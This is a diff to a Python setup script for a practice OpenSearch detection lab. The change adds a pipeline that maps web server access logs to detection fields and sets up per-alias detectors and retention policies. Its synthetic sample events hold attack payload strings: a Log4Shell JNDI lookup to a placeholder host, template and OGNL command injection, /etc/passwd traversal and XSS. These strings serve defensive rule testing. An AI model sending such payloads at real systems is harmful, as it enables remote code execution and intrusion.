@@ -35,8 +35,17 @@ LIVE_TEMPLATE, SAMPLE_TEMPLATE, OLD_TEMPLATE = "practice-juice-shop", "practice-
 # index over each day. The date-math name makes each rollover take that day's date.
 LIVE_ALIAS = "practice-juice-shop"
 LIVE_WRITE_INDEX = "<practice-juice-shop-{now/d}-000001>"
-LIVE_ROLLOVER = re.compile(r"^practice-juice-shop-\d{4}\.\d{2}\.\d{2}-\d{6}$")
+# 다른 웹 서버의 접속 로그(nginx·Apache·Caddy·Traefik·ECS 등)가 들어오는 별칭. 수집 파이프라인이 모양이 다른
+# 로그를 탐지 규칙이 읽는 필드로 맞추므로(web_processors), 두 별칭을 같은 규칙으로 본다.
+WEB_ALIAS = "practice-web-logs"
+WEB_PIPELINE = WEB_TEMPLATE = "practice-web-logs"
+WEB_DATASET, WEB_UNPARSED = "web.access", "web.unparsed"
+WATCHED = (LIVE_ALIAS, WEB_ALIAS)
+WRITE_INDEXES = {LIVE_ALIAS: LIVE_WRITE_INDEX, WEB_ALIAS: "<practice-web-logs-{now/d}-000001>"}
+LIVE_ROLLOVER = re.compile(r"^practice-(?:juice-shop|web-logs)-\d{4}\.\d{2}\.\d{2}-\d{6}$")
 ROLLOVER_POLICY = "artex-live-rollover"
+# 웹 로그는 없는 날이 많으므로 날마다 빈 인덱스를 만들지 않게 이레마다 넘긴다.
+WEB_ROLLOVER_POLICY, WEB_ROLLOVER_DAYS = "artex-web-rollover", 7
 LOG_TYPE = "artex_web"
 DETECTOR = "artex-practice-juice-shop"
 RULES_DIR = Path(__file__).resolve().parent.parent / "lab" / "practice-opensearch" / "siem-rules"
@@ -49,7 +58,7 @@ SAMPLE_INDEX = "practice-sample-web"
 # this one covers OpenSearch's own security audit log and the daily request log
 # indexes made before rollover (practice-juice-shop-<date>).
 RETENTION_POLICY = "artex-log-retention"
-RETENTION_PATTERNS = ["practice-juice-shop-2*", "security-auditlog-*"]
+RETENTION_PATTERNS = ["practice-juice-shop-2*", "practice-web-logs-2*", "security-auditlog-*"]
 RETENTION_DEFAULT_DAYS = 90
 TARGET = "juice-shop:3000"
 DEMO_USERS = ("anomalyadmin", "kibanaro", "logstash", "readall", "snapshotrestore")
@@ -202,12 +211,12 @@ def security(node, reader_password, writer_password):
         ],
     })
     node.call("PUT", f"/_plugins/_security/api/roles/{WRITER_ROLE}", {
-        "description": "실습 로그 수집기: practice-juice-shop-* 쓰기",
+        "description": "로그 수집기: practice-juice-shop-*, practice-web-logs-* 쓰기",
         "cluster_permissions": ["cluster_composite_ops", "cluster_monitor"],
         # Writes go through the alias into its write index; the writer makes no index of
         # its own, so a write before setup has made the alias fails (and is retried)
         # instead of creating a plain index that would take the alias's name.
-        "index_permissions": [{"index_patterns": [LIVE_ALIAS, "practice-juice-shop-*"],
+        "index_permissions": [{"index_patterns": [name for alias in WATCHED for name in (alias, f"{alias}-*")],
                                "allowed_actions": ["crud", "indices:admin/mapping/put"]}],
     })
     for user, password, role, note in (
@@ -221,10 +230,10 @@ def security(node, reader_password, writer_password):
 KEYWORD = {"type": "keyword", "ignore_above": 2048}
 
 # 탐지 규칙이 대소문자를 바꾸거나 한 번 더 인코딩하거나 SQL 주석을 끼운 페이로드도 보도록, 수집 파이프라인이
-# 쿼리와 본문 필드의 정규화한 사본을 더한다(원래 필드는 그대로 둔다). 새로 들어오는 로그에만 붙으므로
+# 경로·쿼리·본문 필드의 정규화한 사본을 더한다(원래 필드는 그대로 둔다). 새로 들어오는 로그에만 붙으므로
 # 다시 색인할 필요가 없다. 정규화: % 인코딩을 두 번 풀고(뒤에 16진수 두 자리가 없는 % 는 글자 그대로),
 # 소문자로 바꾸고, /* */ 주석을 공백 하나로, 이어진 공백을 공백 하나로 바꾼다.
-NORMALIZED = {"query": "query_norm", "body_fields": "body_fields_norm"}
+NORMALIZED = {"path": "path_norm", "query": "query_norm", "body_fields": "body_fields_norm"}
 _STRAY_PERCENT = r"%(?![0-9A-Fa-f]{2})"
 
 
@@ -275,7 +284,7 @@ def index_mappings():
             # 감사 프록시가 JSON 본문에서 남긴 필드(이름=값&...): 로그인 email, 피드백 comment, 공격으로 보이는 값.
             "body_fields": keyword, "body_too_large": {"type": "boolean"},
             # 수집 파이프라인이 더하는 정규화 사본(NORMALIZED). 탐지 규칙이 대소문자·인코딩 우회를 볼 때 쓴다.
-            "query_norm": keyword, "body_fields_norm": keyword,
+            "path_norm": keyword, "query_norm": keyword, "body_fields_norm": keyword,
             "action": keyword, "event_kind": keyword, "artex_verification_id": keyword, "source_ip": {"type": "ip"},
             # 감사 프록시가 믿는 앞단을 거친 요청의 앞단 주소, 그리고 요청에 있던 X-Forwarded-For 원문.
             "peer_ip": {"type": "ip"}, "forwarded_for": keyword,
@@ -287,6 +296,186 @@ def index_mappings():
                 "location": {"type": "geo_point"}}},
         },
     }
+
+
+# 웹 서버 로그에서 규칙이 읽는 필드를 찾는 이름들. 앞의 것부터 본다. 점은 안쪽 필드다.
+# nginx JSON(변수 이름 그대로) · ECS(Filebeat, Elastic Agent) · Caddy · Traefik · Fluent Bit 의 nginx·apache2 파서.
+WEB_NAMES = {
+    "request": ["request"],  # "GET /a?b=c HTTP/1.1"
+    "uri": ["request_uri", "request.uri", "url.original", "RequestPath", "uri"],  # 경로와 쿼리가 함께 있는 값
+    "method": ["method", "request_method", "http.request.method", "request.method", "RequestMethod"],
+    "path": ["path", "url.path"],
+    "query": ["query", "url.query", "query_string", "args"],
+    "status": ["status", "http.response.status_code", "DownstreamStatus", "code"],
+    "response_bytes": ["response_bytes", "body_bytes_sent", "http.response.body.bytes", "bytes_sent", "DownstreamContentSize", "size"],
+    "source_ip": ["source_ip", "remote_addr", "client.ip", "source.ip", "request.client_ip", "request.remote_ip",
+                  "ClientHost", "remote", "remote_ip", "client_ip", "host"],
+    "user_agent": ["user_agent.original", "user_agent", "http_user_agent", "request.headers.User-Agent", "request_User-Agent", "agent"],
+    "user": ["user.name", "user", "remote_user", "user_id", "ClientUsername"],
+    "target": ["target", "url.domain", "http_host", "request.host", "RequestHost", "server_name"],
+    "time": ["time_iso8601", "time_local", "StartUTC", "ts", "time", "timestamp", "@timestamp"],
+}
+# 보내는 쪽이 이미 규칙의 이름으로 넣었으면 그대로 두는 필드.
+WEB_KEEP = ["message", "log_file", "log_offset", "body_fields", "session", "action", "forwarded_for", "artex_verification_id"]
+# 접속 로그 한 줄: nginx 기본 형식(combined)과 Apache common·combined, 앞에 가상 호스트가 붙은 것까지.
+WEB_LINE = (r'^(?:%{NOTSPACE:web_line.target} )?%{IP:web_line.source_ip} %{NOTSPACE} %{WEBUSER:web_line.user} '
+            r'\[%{HTTPDATE:web_line.time_local}\] "%{WEBQUOTED:web_line.request}" %{INT:web_line.status} '
+            r'(?:%{INT:web_line.response_bytes}|-)(?: "%{WEBQUOTED}" "%{WEBQUOTED:web_line.user_agent}")?')
+# 규칙이 읽는 필드만 맨 위에 두고, 나머지는 색인하지 않는 original 에 담는다. 로그마다 같은 이름을 다른
+# 형식으로 쓰므로(user 가 글자이거나 묶음이거나) 그대로 색인하면 먼저 온 형식과 다른 로그가 거절된다.
+WEB_SCRIPT = """
+def at(Map doc, String name) {
+  if (doc.containsKey(name)) { return doc.get(name); }
+  for (int dot = name.indexOf('.'); dot > 0; dot = name.indexOf('.', dot + 1)) {
+    def inner = doc.get(name.substring(0, dot));
+    if (inner instanceof Map) {
+      def found = at(inner, name.substring(dot + 1));
+      if (found != null) { return found; }
+    }
+  }
+  return null;
+}
+String pick(List docs, List names) {
+  for (doc in docs) {
+    for (name in names) {
+      def value = at(doc, name);
+      if (value instanceof List) { value = value.isEmpty() ? null : value.get(0); }
+      if (value == null || value instanceof Map) { continue; }
+      String text = value.toString().trim();
+      if (text.length() > 0 && text != '-') { return text; }
+    }
+  }
+  return null;
+}
+def number(String text) {
+  if (text == null) { return null; }
+  try { return Long.parseLong(text); } catch (NumberFormatException e) { return null; }
+}
+boolean address(String text) {
+  boolean six = text.indexOf(':') >= 0;
+  if (!six && text.indexOf('.') < 0) { return false; }
+  for (int i = 0; i < text.length(); i++) {
+    if ((six ? '0123456789abcdefABCDEF:.' : '0123456789.').indexOf(text.substring(i, i + 1)) < 0) { return false; }
+  }
+  return true;
+}
+void put(Map out, String name, String text, int limit) {
+  if (text == null || text.length() == 0) { return; }
+  if (text.length() > limit) {
+    out[name] = text.substring(0, limit);
+    out[name + '_truncated'] = true;
+  } else {
+    out[name] = text;
+  }
+}
+
+List docs = ctx.web_line instanceof Map ? [ctx.web_line, ctx] : [ctx];
+Map names = params.names;
+Map out = [:];
+
+String method = pick(docs, names.method);
+String uri = null;
+String request = pick(docs, names.request);
+if (request != null && request.indexOf(' ') > 0) {
+  int start = request.indexOf(' '), end = request.lastIndexOf(' HTTP/');
+  method = request.substring(0, start);
+  uri = end > start ? request.substring(start + 1, end) : request.substring(start + 1);
+}
+if (uri == null) { uri = pick(docs, names.uri); }
+String query = null;
+if (uri == null) {
+  uri = pick(docs, names.path);
+  query = pick(docs, names.query);
+}
+if (uri != null) {
+  if (uri.startsWith('http://') || uri.startsWith('https://')) {
+    int slash = uri.indexOf('/', uri.indexOf('://') + 3);
+    uri = slash < 0 ? '/' : uri.substring(slash);
+  }
+  int mark = uri.indexOf('?');
+  if (mark >= 0) {
+    query = uri.substring(mark + 1);
+    uri = uri.substring(0, mark);
+  }
+}
+if (query != null && query.startsWith('?')) { query = query.substring(1); }
+put(out, 'method', method, 64);
+put(out, 'path', uri, params.limit);
+put(out, 'query', query, params.limit);
+put(out, 'user_agent', pick(docs, names.user_agent), params.limit);
+put(out, 'user', pick(docs, names.user), 256);
+put(out, 'target', pick(docs, names.target), 256);
+
+def status = number(pick(docs, names.status));
+if (status != null && status >= 100 && status <= 999) { out.status = status; }
+def bytes = number(pick(docs, names.response_bytes));
+if (bytes != null) { out.response_bytes = bytes; }
+String source = pick(docs, names.source_ip);
+if (source != null && source.indexOf(',') > 0) { source = source.substring(0, source.indexOf(',')).trim(); }
+if (source != null && address(source)) { out.source_ip = source; }
+
+String time = pick(docs, names.time);
+if (time != null) {
+  try {
+    BigDecimal seconds = new BigDecimal(time);
+    if (seconds.compareTo(new BigDecimal('100000000000')) > 0) { seconds = seconds.movePointLeft(3); }
+    time = seconds.toPlainString();
+  } catch (NumberFormatException e) { }
+}
+def received = ctx.get('@timestamp');
+
+boolean web = out.path != null || out.status != null;
+Map rest = [:];
+for (key in new ArrayList(ctx.keySet())) {
+  if (key.startsWith('_') || params.keep.contains(key)) { continue; }
+  def value = ctx.remove(key);
+  if (key != 'web_line' && key != '@timestamp') { rest[key] = value; }
+}
+if (!rest.isEmpty()) { ctx.original = rest; }
+ctx.putAll(out);
+ctx.event = ['dataset': web ? params.dataset : params.unparsed];
+ctx.event_kind = web ? 'audit' : 'other';
+if (received != null) { ctx['@timestamp'] = received; }
+if (time != null) { ctx.web_time = time; }
+"""
+
+
+def web_mappings():
+    """웹 로그 인덱스 매핑. 감사 로그와 같은 필드에, 규칙이 읽지 않는 나머지를 색인하지 않고 담는 original 을 더한다."""
+    mappings = index_mappings()
+    mappings["properties"].update({
+        "original": {"type": "object", "enabled": False}, "log_file": KEYWORD, "log_offset": {"type": "long"},
+        "path_truncated": {"type": "boolean"}, "query_truncated": {"type": "boolean"}})
+    return mappings
+
+
+def web_processors():
+    """웹 서버 로그 한 건을 감사 프록시 로그와 같은 필드로 맞추는 수집 파이프라인 처리기."""
+    lined = "ctx.web_line?.request != null"
+    return [
+        # 수집기에 따라 한 줄이 log(Fluent Bit)에 있거나 message(Filebeat, Vector)에 있다.
+        {"rename": {"if": "ctx.log instanceof String && ctx.message == null", "field": "log", "target_field": "message"}},
+        {"json": {"if": "ctx.message instanceof String && ctx.message.startsWith('{')", "field": "message",
+                  "target_field": "web_line", "ignore_failure": True}},
+        {"grok": {"if": "ctx.message instanceof String && !ctx.message.startsWith('{')", "field": "message",
+                  "patterns": [WEB_LINE], "pattern_definitions": {"WEBQUOTED": r'(?:[^"\\]|\\.)*', "WEBUSER": r".+?"},
+                  "ignore_failure": True}},
+        # 한 줄 로그에서는 웹 서버가 따옴표 등을 \x22 나 \" 로 바꿔 적는다. 규칙이 읽을 수 있게 되돌린다.
+        {"gsub": {"if": lined, "field": "web_line.request", "pattern": r"\\x([0-9A-Fa-f]{2})", "replacement": "%$1", "ignore_failure": True}},
+        {"gsub": {"if": lined, "field": "web_line.request", "pattern": r'\\(["\\])', "replacement": "$1", "ignore_failure": True}},
+        {"script": {"lang": "painless", "source": WEB_SCRIPT, "params": {
+            "names": WEB_NAMES, "keep": WEB_KEEP, "limit": KEYWORD["ignore_above"], "dataset": WEB_DATASET, "unparsed": WEB_UNPARSED}}},
+        {"set": {"field": "@timestamp", "value": "{{{_ingest.timestamp}}}", "override": False}},
+        {"date": {"if": "ctx.web_time != null", "field": "web_time", "target_field": "@timestamp",
+                  "formats": ["ISO8601", "dd/MMM/yyyy:HH:mm:ss Z", "UNIX"], "ignore_failure": True}},
+        {"remove": {"field": "web_time", "ignore_missing": True}},
+        # 같은 파일의 같은 줄을 다시 받으면 같은 문서가 되게 한다(로그 수집기가 파일과 위치를 붙여 보낸다).
+        {"fingerprint": {"if": "ctx.log_file != null && ctx.log_offset != null", "fields": ["log_file", "log_offset", "message"],
+                         "target_field": "id", "hash_method": "SHA-256@2.16.0"}},
+        # 앞에 붙는 해시 이름과 주소에 쓸 수 없는 글자를 뺀다.
+        {"gsub": {"field": "id", "pattern": "^[^:]+:|[/+=]", "replacement": "", "ignore_missing": True}},
+        {"set": {"if": "ctx.id != null", "field": "_id", "value": "{{{id}}}"}},
+    ] + [step for source, target in NORMALIZED.items() for step in normalize_processors(source, target)]
 
 
 def templates(node):
@@ -313,7 +502,21 @@ def templates(node):
         "index_patterns": ["practice-juice-shop-*"], "priority": 200,
         "template": {**body, "settings": {**body["settings"],
                                           "plugins.index_state_management.rollover_alias": LIVE_ALIAS}}})
-    moved = live_alias(node)
+    node.call("PUT", f"/_ingest/pipeline/{WEB_PIPELINE}", {
+        "description": "다른 웹 서버의 접속 로그를 탐지 규칙이 읽는 필드로 맞춘다", "processors": web_processors(),
+        # 뜻밖의 모양 하나 때문에 거절하지 않는다. 거절하면 수집기가 그 묶음을 끝없이 다시 보낸다.
+        "on_failure": [
+            {"remove": {"field": ["web_line", "web_time", "original"], "ignore_missing": True}},
+            {"set": {"field": "event", "value": {"dataset": WEB_UNPARSED}}},
+            {"set": {"field": "event_kind", "value": "other"}},
+            {"set": {"field": "@timestamp", "value": "{{{_ingest.timestamp}}}", "override": False}},
+        ]})
+    node.call("PUT", f"/_index_template/{WEB_TEMPLATE}", {
+        "index_patterns": [f"{WEB_ALIAS}-*"], "priority": 200,
+        "template": {"settings": {**body["settings"], "default_pipeline": WEB_PIPELINE,
+                                  "plugins.index_state_management.rollover_alias": WEB_ALIAS},
+                     "mappings": web_mappings()}})
+    moved = [write_alias(node, alias) for alias in WATCHED]
     node.call("PUT", "/practice-juice-shop-*/_mapping",
               {"properties": {"user_agent": KEYWORD, "query": KEYWORD, "body_fields": KEYWORD, "response_bytes": {"type": "long"},
                               **{target: KEYWORD for target in NORMALIZED.values()}}})
@@ -323,25 +526,25 @@ def templates(node):
                           {"properties": {"peer_ip": {"type": "ip"}, "forwarded_for": KEYWORD}}, ok=(200, 400))
     if status == 400:
         print("  ! peer_ip 형식을 지금 인덱스에 두지 못했습니다(이미 다른 형식으로 쌓임). 다음 롤오버부터 적용됩니다.")
-    return moved
+    return any(moved)
 
 
-def live_alias(node):
+def write_alias(node, alias):
     """The alias the shipper writes through and the detector watches, with a write index.
     True when the write index had to be made or moved."""
-    status, found = node.call("GET", f"/_alias/{LIVE_ALIAS}", ok=(200, 404))
+    status, found = node.call("GET", f"/_alias/{alias}", ok=(200, 404))
     members = found if status == 200 else {}
-    writing = [name for name, info in members.items() if info["aliases"][LIVE_ALIAS].get("is_write_index")]
+    writing = [name for name, info in members.items() if info["aliases"][alias].get("is_write_index")]
     if writing and LIVE_ROLLOVER.match(writing[0]):
         return False
     # Before rollover the shipper wrote one index per day itself and the alias had no
     # write index. Make today's write index and move the flag to it in one step, so the
     # alias never has two; the earlier indexes stay in the alias for searching.
-    path = "/" + urllib.parse.quote(LIVE_WRITE_INDEX, safe="")
+    path = "/" + urllib.parse.quote(WRITE_INDEXES[alias], safe="")
     status, made = node.call("GET", path, ok=(200, 404))
     name = next(iter(made)) if status == 200 else node.call("PUT", path)[1]["index"]
-    actions = [{"add": {"index": name, "alias": LIVE_ALIAS, "is_write_index": True}}]
-    actions += [{"add": {"index": other, "alias": LIVE_ALIAS, "is_write_index": False}}
+    actions = [{"add": {"index": name, "alias": alias, "is_write_index": True}}]
+    actions += [{"add": {"index": other, "alias": alias, "is_write_index": False}}
                 for other in members if other != name]
     node.call("POST", "/_aliases", {"actions": actions})
     return True
@@ -361,12 +564,15 @@ RETIRED_KEEP = 3
 RULES_PER_DETECTOR = 10
 
 
+# 탐지기는 별칭마다 따로 둔다. 하나가 두 별칭을 보게 하면, 탐지기를 만든 뒤 처음 도는 때까지(1분) 두 번째 별칭에
+# 들어온 로그를 검사하지 않고 지나간다(만들 때 첫 별칭의 읽은 자리만 적어 둔다, 2.19.9 에서 확인). 웹 로그를
+# 폴더에 넣고 처음 켜면 그 로그가 모두 여기에 걸린다.
 def detector_body(name, rule_ids, enabled=True, indices=(LIVE_ALIAS,)):
     return {
         "name": name, "type": "detector", "detector_type": LOG_TYPE, "enabled": enabled,
         "schedule": {"period": {"interval": 1, "unit": "MINUTES"}},
         "inputs": [{"detector_input": {
-            "description": "ARTEX 실습: 감사 프록시의 Juice Shop 요청 로그",
+            "description": "ARTEX: 감사 프록시의 요청 로그와 다른 웹 서버의 접속 로그",
             "indices": list(indices), "custom_rules": [{"id": i} for i in rule_ids], "pre_packaged_rules": []}}],
         # One alert per rule match; no notification channel is attached in the lab.
         "triggers": [{"name": "practice-any-rule", "severity": "3", "types": [LOG_TYPE],
@@ -382,9 +588,9 @@ def detector_rule_ids(hit):
     return [rule["id"] for rule in detector_input(hit)["custom_rules"]]
 
 
-def detector_name(n):
-    """지금 탐지기의 이름: DETECTOR, DETECTOR-2, DETECTOR-3, …"""
-    return DETECTOR if n == 0 else f"{DETECTOR}-{n + 1}"
+def detector_name(n, alias=LIVE_ALIAS):
+    """지금 탐지기의 이름: artex-<별칭>, artex-<별칭>-2, artex-<별칭>-3, …"""
+    return f"artex-{alias}" if n == 0 else f"artex-{alias}-{n + 1}"
 
 
 def retired_at(hit):
@@ -396,7 +602,8 @@ def practice_detectors(node):
     """(지금 탐지기 목록, 물러난 탐지기 목록(오래된 것부터))."""
     _, found = node.call("POST", f"{SAP}/detectors/_search", {"size": 100, "query": {"match_all": {}}})
     hits = found["hits"]["hits"]
-    active = sorted((hit for hit in hits if re.fullmatch(re.escape(DETECTOR) + r"(-\d+)?", hit["_source"].get("name", ""))),
+    current = "|".join(re.escape(detector_name(0, alias)) for alias in WATCHED)
+    active = sorted((hit for hit in hits if re.fullmatch(rf"(?:{current})(-\d+)?", hit["_source"].get("name", ""))),
                     key=lambda hit: (len(hit["_source"]["name"]), hit["_source"]["name"]))
     retired = sorted((hit for hit in hits if hit["_source"].get("name", "").startswith(RETIRED_PREFIX)),
                      key=lambda hit: hit["_source"]["name"])
@@ -425,8 +632,8 @@ def rule_files_by_title():
 
 
 def siem(node, renew=False, now=None):
-    """Security Analytics: custom log type, Sigma rules and their detectors, at most
-    RULES_PER_DETECTOR rules each (idempotent). `renew` replaces the detectors even when
+    """Security Analytics: custom log type, Sigma rules and their detectors, one set for
+    each watched alias with at most RULES_PER_DETECTOR rules a detector (idempotent). `renew` replaces the detectors even when
     their rules are the same: one made while the alias had no write index never kept its
     place in the request log.
 
@@ -448,10 +655,10 @@ def siem(node, renew=False, now=None):
         if title in files and title not in reuse and text.strip() == files[title].strip():
             reuse[title] = rule_id
     if active and not renew and len(reuse) == len(files):
-        held = [detector_rule_ids(hit) for hit in active]
-        if (sorted(rule_id for ids in held for rule_id in ids) == sorted(reuse.values())
-                and all(len(ids) <= RULES_PER_DETECTOR for ids in held)
-                and all(detector_input(hit)["indices"] == [LIVE_ALIAS] for hit in active)):
+        held = {alias: [detector_rule_ids(hit) for hit in active if detector_input(hit)["indices"] == [alias]] for alias in WATCHED}
+        if (all(sorted(rule_id for ids in held[alias] for rule_id in ids) == sorted(reuse.values()) for alias in WATCHED)
+                and all(len(detector_rule_ids(hit)) <= RULES_PER_DETECTOR for hit in active)
+                and len(active) == sum(map(len, held.values()))):
             return len(files)
     stamp = (now or datetime.now(timezone.utc)).strftime("%Y%m%d-%H%M%S")
     for n, hit in enumerate(active):
@@ -466,8 +673,10 @@ def siem(node, renew=False, now=None):
             continue
         _, out = node.call("POST", f"{SAP}/rules?category={LOG_TYPE}", text)
         rule_ids.append(out["_id"])
-    for n, start in enumerate(range(0, len(rule_ids), RULES_PER_DETECTOR)):
-        node.call("POST", f"{SAP}/detectors", detector_body(detector_name(n), rule_ids[start:start + RULES_PER_DETECTOR]))
+    for alias in WATCHED:
+        for n, start in enumerate(range(0, len(rule_ids), RULES_PER_DETECTOR)):
+            node.call("POST", f"{SAP}/detectors", detector_body(
+                detector_name(n, alias), rule_ids[start:start + RULES_PER_DETECTOR], indices=(alias,)))
     latest = sorted({retired_at(hit) for hit in retired})[-RETIRED_KEEP:]
     kept = [hit for hit in retired if retired_at(hit) in latest]
     for hit in retired:
@@ -547,6 +756,8 @@ def sample_events(now):
         (-47, "GET", "/ftp/coupons_2013.md.bak", 403, "US", "203.0.113.11", "", "s-us", B),
         # 반사형 XSS 시도(initial_access/t1190)
         (-46, "GET", '/rest/products/search?q=<iframe src="javascript:alert(`xss`)">', 200, "US", "203.0.113.11", "", "s-us", B),
+        # 소스 저장소 폴더 찾기(discovery/t1083)
+        (-43, "GET", "/.git/config", 404, "US", "203.0.113.11", "", "s-us", B),
         (-45, "GET", "/api/Users", 200, "US", "203.0.113.11", "", "s-us", B),
         (-44, "GET", "/rest/admin/application-configuration", 200, "US", "203.0.113.11", "", "s-us", B),
         # 인도: Nuclei 스캐너
@@ -556,6 +767,10 @@ def sample_events(now):
         (-14, "GET", "/ftp/eastere.gg", 403, "IN", "203.0.113.200", "", "s-in", NUCLEI_UA),
         # 경로 탐색·로컬 파일 포함 시도(discovery/t1083)
         (-12, "GET", "/?file=../../../../etc/passwd", 200, "IN", "203.0.113.200", "", "s-in", NUCLEI_UA),
+        # 템플릿·JNDI·자바 코드 주입 시도(initial_access/t1190)
+        (-11, "GET", "/?name={{7*7}}", 200, "IN", "203.0.113.200", "", "s-in", NUCLEI_UA),
+        (-10, "GET", "/?x=${jndi:ldap://203.0.113.200/a}", 200, "IN", "203.0.113.200", "", "s-in", NUCLEI_UA),
+        (-9, "GET", '/${@java.lang.Runtime@getRuntime().exec("id")}/', 404, "IN", "203.0.113.200", "", "s-in", NUCLEI_UA),
     ]
     for minutes, method, target, status, iso, ip, user, session, ua in plan:
         path, _, query = target.partition("?")
@@ -592,6 +807,7 @@ def reseed(node):
 INDEX_PATTERNS = (
     ("practice-juice-shop", "practice-juice-shop-*"),
     ("practice-sample-web", SAMPLE_INDEX),
+    (WEB_ALIAS, f"{WEB_ALIAS}-*"),
 )
 
 
@@ -1039,20 +1255,26 @@ def ism_attach(node, policy_id, names):
         node.call("POST", f"/_plugins/_ism/change_policy/{batch}", {"policy_id": policy_id})
 
 
-def retention(node, days):
-    """Index State Management: a new request log write index each day, and log indexes
-    deleted once they are older than `days`."""
-    ism_policy(node, ROLLOVER_POLICY, {"policy": {
-        "description": f"ARTEX 실습 요청 로그: 하루마다 새 쓰기 인덱스로 넘기고 {days}일 뒤에 지운다",
+def rollover_policy(alias, every, days):
+    return {"policy": {
+        "description": f"ARTEX 요청 로그({alias}): {every}일마다 새 쓰기 인덱스로 넘기고 {days}일 뒤에 지운다",
         "default_state": "hot",
         "states": [
-            {"name": "hot", "actions": [{"rollover": {"min_index_age": "1d"}}],
+            {"name": "hot", "actions": [{"rollover": {"min_index_age": f"{every}d"}}],
              "transitions": [{"state_name": "delete", "conditions": {"min_index_age": f"{days}d"}}]},
             {"name": "delete", "actions": [{"delete": {}}], "transitions": []},
         ],
         # Above the retention policy, whose pattern these names also match.
-        "ism_template": [{"index_patterns": ["practice-juice-shop-2*-0*"], "priority": 200}],
-    }})
+        "ism_template": [{"index_patterns": [f"{alias}-2*-0*"], "priority": 200}],
+    }}
+
+
+def retention(node, days):
+    """Index State Management: a new write index for the request logs each day and for the
+    web server logs each week, and log indexes deleted once they are older than `days`."""
+    rollovers = {LIVE_ALIAS: ROLLOVER_POLICY, WEB_ALIAS: WEB_ROLLOVER_POLICY}
+    ism_policy(node, ROLLOVER_POLICY, rollover_policy(LIVE_ALIAS, 1, days))
+    ism_policy(node, WEB_ROLLOVER_POLICY, rollover_policy(WEB_ALIAS, min(WEB_ROLLOVER_DAYS, days), days))
     policy = {"policy": {
         "description": f"ARTEX 실습 로그와 OpenSearch 감사 로그를 {days}일 뒤에 지운다",
         "default_state": "keep",
@@ -1067,13 +1289,15 @@ def retention(node, days):
     ism_policy(node, RETENTION_POLICY, policy)
     _, found = node.call("GET", "/_resolve/index/" + ",".join(RETENTION_PATTERNS))
     names = sorted(index["name"] for index in found.get("indices", []))
-    ism_attach(node, ROLLOVER_POLICY, [name for name in names if LIVE_ROLLOVER.match(name)])
+    for alias, rollover in rollovers.items():
+        ism_attach(node, rollover, [name for name in names if LIVE_ROLLOVER.match(name) and name.startswith(alias)])
     ism_attach(node, RETENTION_POLICY, [name for name in names if not LIVE_ROLLOVER.match(name)])
 
 
 def log_source(pin, reader_password):
     """What opensearch-start.sh hands to `artex logs connect`: the live request logs, read with
-    the read-only account. The samples are left out, so what shows up is what really happened."""
+    the read-only account, and other web servers' logs. The samples are left out, so what shows up
+    is what really happened."""
     return {
         "name": "실습 OpenSearch",
         "enabled": True,
@@ -1090,6 +1314,8 @@ def log_source(pin, reader_password):
             "streams": [
                 {"index": "practice-juice-shop-*", "kind": "audit", "sourcetype": "juice_shop.audit"},
                 {"index": "practice-juice-shop-*", "kind": "alert", "findings": LOG_TYPE},
+                {"index": f"{WEB_ALIAS}-*", "kind": "audit", "sourcetype": WEB_DATASET},
+                {"index": f"{WEB_ALIAS}-*", "kind": "alert", "findings": LOG_TYPE},
             ],
         },
     }
@@ -1155,6 +1381,7 @@ def main():
     _, who = reader.call("GET", "/_plugins/_security/authinfo")
     _, count = reader.call("GET", f"/{SAMPLE_INDEX}/_count")
     _, live = reader.call("GET", "/practice-juice-shop-*/_count")
+    _, web = reader.call("GET", f"/{WEB_ALIAS}-*/_count")
     _, findings = reader.call("GET", f"/_plugins/_security_analytics/findings/_search?detectorType={LOG_TYPE}&size=1")
     if who.get("user_name") != READER_USER or count.get("count") != samples or "total_findings" not in findings:
         sys.exit("조회 전용 계정 확인에 실패했습니다.")
@@ -1172,10 +1399,13 @@ def main():
     {SAMPLE_INDEX}     practice.sample.alert  경보
     practice-juice-shop-*   juice_shop.audit       감사   감사 프록시 실제 로그 {live.get('count', 0)}건
     practice-juice-shop-*   juice_shop.alert       경보
+    {WEB_ALIAS}-*     {WEB_DATASET}             감사   다른 웹 서버 접속 로그 {web.get('count', 0)}건
   탐지 (Security Analytics)
     로그 유형 {LOG_TYPE} · 탐지기 {', '.join(hit['_source']['name'] for hit in practice_detectors(admin)[0])} · 규칙 {rules}개 · 탐지 결과 {findings.get('total_findings', 0)}건
     ARTEX 경보 스트림: 인덱스 practice-juice-shop-* · 종류 경보 · 탐지 로그 유형 {LOG_TYPE}
+                       인덱스 {WEB_ALIAS}-* · 종류 경보 · 탐지 로그 유형 {LOG_TYPE}
   보존            실제 로그는 별칭 {LIVE_ALIAS} 로 쓰고 하루마다 새 인덱스로 넘깁니다.
+                  웹 서버 로그는 별칭 {WEB_ALIAS} 로 쓰고 {WEB_ROLLOVER_DAYS}일마다 넘깁니다.
                   로그 인덱스와 OpenSearch 감사 로그는 {days}일 뒤에 지워집니다
   조사 예시      대상 {TARGET}, 경로 /ftp, 최근 3시간
 """
